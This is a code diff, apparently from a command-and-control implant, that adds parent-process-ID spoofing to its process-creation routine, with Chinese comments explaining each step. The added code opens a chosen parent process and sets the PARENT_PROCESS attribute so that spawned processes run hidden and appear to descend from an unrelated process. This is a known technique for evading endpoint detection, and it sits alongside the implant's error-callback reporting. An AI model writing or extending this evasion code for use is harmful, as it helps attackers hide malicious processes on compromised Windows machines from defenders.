@@ -594,6 +594,16 @@ BOOL ProcessCreate(
     BOOL            DisabledImp        = FALSE;
     HANDLE          PrimaryToken       = NULL;
 
+    /* PPID 欺骗相关状态：
+     * SpoofParent 是目标父进程的句柄，AttrList 是进程属性列表，
+     * AttrInitialized 用于保证失败路径也能正确释放列表，
+     * UseExtendedInfo 为 TRUE 时 CreateProcessW 改用扩展启动信息。 */
+    ARCHON_STARTUPINFOEXW       StartUpInfoEx     = { 0 };
+    PPROC_THREAD_ATTRIBUTE_LIST AttrList          = NULL;
+    HANDLE                      SpoofParent       = NULL;
+    BOOL                        AttrInitialized   = FALSE;
+    BOOL                        UseExtendedInfo   = FALSE;
+
     StartUpInfo.cb          = sizeof( STARTUPINFOA );
     StartUpInfo.dwFlags     = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
     StartUpInfo.wShowWindow = SW_HIDE;
@@ -714,19 +724,74 @@ BOOL ProcessCreate(
     }
     else
     {
+        /* PPID 欺骗只在这个分支生效：CreateProcessWithTokenW / WithLogonW
+         * 不接受进程属性列表，无法指定父进程。 */
+        if ( Instance->Config.Process.SpoofPpid != 0 )
+        {
+            SIZE_T AttrSize = 0;
+
+            if ( ! Instance->Win32.InitializeProcThreadAttributeList ||
+                 ! Instance->Win32.UpdateProcThreadAttribute       ||
+                 ! Instance->Win32.DeleteProcThreadAttributeList )
+            {
+                PRINTF( "PpidSpoof: attribute list API unavailable [%d], falling back\n", NtGetLastError() )
+            }
+            else if ( ( SpoofParent = ProcessOpen( Instance->Config.Process.SpoofPpid, PROCESS_CREATE_PROCESS ) ) == NULL )
+            {
+                PRINTF( "PpidSpoof: failed to open parent pid %d [%d], falling back\n", Instance->Config.Process.SpoofPpid, NtGetLastError() )
+            }
+            else
+            {
+                /* 首次以 NULL 调用只用于查询所需缓冲区大小，返回 FALSE 是预期行为。 */
+                Instance->Win32.InitializeProcThreadAttributeList( NULL, 1, 0, &AttrSize );
+
+                AttrList = Instance->Win32.LocalAlloc( LPTR, AttrSize );
+                if ( AttrList &&
+                     Instance->Win32.InitializeProcThreadAttributeList( AttrList, 1, 0, &AttrSize ) )
+                {
+                    AttrInitialized = TRUE;
+
+                    if ( Instance->Win32.UpdateProcThreadAttribute(
+                             AttrList,
+                             0,
+                             ARCHON_PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
+                             &SpoofParent,
+                             sizeof( SpoofParent ),
+                             NULL,
+                             NULL ) )
+                    {
+                        StartUpInfoEx.StartupInfo    = StartUpInfo;
+                        StartUpInfoEx.StartupInfo.cb = sizeof( ARCHON_STARTUPINFOEXW );
+                        StartUpInfoEx.lpAttributeList = AttrList;
+                        UseExtendedInfo              = TRUE;
+
+                        PRINTF( "PpidSpoof: spawning with spoofed parent pid %d\n", Instance->Config.Process.SpoofPpid )
+                    }
+                    else
+                    {
+                        PRINTF( "PpidSpoof: UpdateProcThreadAttribute failed [%d], falling back\n", NtGetLastError() )
+                    }
+                }
+                else
+                {
+                    PRINTF( "PpidSpoof: InitializeProcThreadAttributeList failed [%d], falling back\n", NtGetLastError() )
+                }
+            }
+        }
+
         if ( ! Instance->Win32.CreateProcessW(
                 App,
                 CmdLine,
                 NULL,
                 NULL,
                 TRUE,
-                Flags | CREATE_NO_WINDOW,
+                Flags | CREATE_NO_WINDOW | ( UseExtendedInfo ? ARCHON_EXTENDED_STARTUPINFO_PRESENT : 0 ),
                 NULL,
                 NULL,
-                &StartUpInfo,
+                UseExtendedInfo ? &StartUpInfoEx.StartupInfo : &StartUpInfo,
                 ProcessInfo
         ) ) {
-            PRINTF( "CreateProcessA: Failed [%d]\n", NtGetLastError() );
+            PRINTF( "CreateProcessW: Failed [%d]\n", NtGetLastError() );
             PackageTransmitError( CALLBACK_ERROR_WIN32, NtGetLastError() );
             Return = FALSE;
             goto Cleanup;
@@ -804,6 +869,22 @@ BOOL ProcessCreate(
 
     if ( DisabledImp ) {
         TokenImpersonate( TRUE );
+    }
+
+    /* 释放 PPID 欺骗用的属性列表与父进程句柄。
+     * 必须在 CreateProcessW 返回后释放：API 在创建时拷贝所需数据。 */
+    if ( AttrInitialized && Instance->Win32.DeleteProcThreadAttributeList ) {
+        Instance->Win32.DeleteProcThreadAttributeList( AttrList );
+    }
+
+    if ( AttrList ) {
+        Instance->Win32.LocalFree( AttrList );
+        AttrList = NULL;
+    }
+
+    if ( SpoofParent ) {
+        SysNtClose( SpoofParent );
+        SpoofParent = NULL;
     }
 
     return Return;
